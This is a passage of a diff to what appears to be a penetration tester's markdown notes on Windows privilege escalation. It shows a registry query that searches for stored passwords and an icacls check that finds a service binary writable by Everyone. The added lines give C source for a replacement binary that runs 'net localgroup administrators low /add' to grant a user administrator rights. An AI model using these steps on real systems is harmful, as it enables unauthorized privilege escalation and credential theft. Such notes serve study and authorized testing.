@@ -33,9 +33,20 @@ Search for passwords
 * Search for keywords in registry HKCU: `reg query HKCU /f password /t REG_SZ /s`
 
 ## Exploit file with insecure permission
+Check the file permission for EVERYONE (Full permission)
 * `c:\Program Files\Photodex\ProShow Producer>icacls scsiaccess.exe`
 * `scsiaccess.exe NT AUTHORITY\SYSTEM:(I)(F)`
 * `BUILTIN\Administrators:(I)(F)`
 * `BUILTIN\Users:(I)(RX)`
 * `APPLICATION PACKAGE AUTHORITY\ALL APPLICATION PACKAGES:(I)(RX)`
 * **`Everyone:(I)(F)`**
+
+Create a useradd program to add a user "low" to Administrators
+* `root@kali:~# cat useradd.c`
+* `#include <stdlib.h> /* system, NULL, EXIT_FAILURE */`
+* `int main ()`
+* `{`
+* `int i;`
+* `i=system ("net localgroup administrators low /add");`
+* `return 0;`
+* `}`
